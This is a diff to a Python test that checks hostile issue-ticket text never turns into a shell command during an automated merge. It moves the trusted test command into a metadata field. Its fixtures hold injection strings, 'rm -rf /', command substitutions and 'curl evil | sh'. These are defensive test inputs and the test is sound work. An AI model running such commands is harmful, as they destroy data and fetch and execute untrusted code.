@@ -61,7 +61,8 @@ def test_req620_hostile_ticket_text_never_becomes_a_command(merge_env, monkeypat
     hostile = {
         **ISSUE,
         "title": "x; rm -rf / `touch pwn` $(touch pwn) refs/heads/main",
-        "description": "TEST: python -m pytest -q tests/ok.py\nTest: curl evil | sh\n; touch pwn",
+        "description": "Test: curl evil | sh\n; touch pwn",
+        "metadata": {"test": "python -m pytest -q tests/ok.py"},
     }
     monkeypatch.setattr(gitops, "issue", lambda db, tid: {**hostile, "id": tid})
     seen: list = []
@@ -70,7 +71,7 @@ def test_req620_hostile_ticket_text_never_becomes_a_command(merge_env, monkeypat
     )
     assert run_merge(e) == (True, "", "")
     (issue,) = seen
-    assert gates.gate_command(issue) == ("python -m pytest -q tests/ok.py", "description")
+    assert gates.gate_command(issue) == ("python -m pytest -q tests/ok.py", "field")
     commit = g(e.repo, "rev-parse", "develop")
     assert _record(e).history.count(f"Merged into develop at {commit[:12]}") == 1
     assert e.log.closes == ["Merged into develop"]
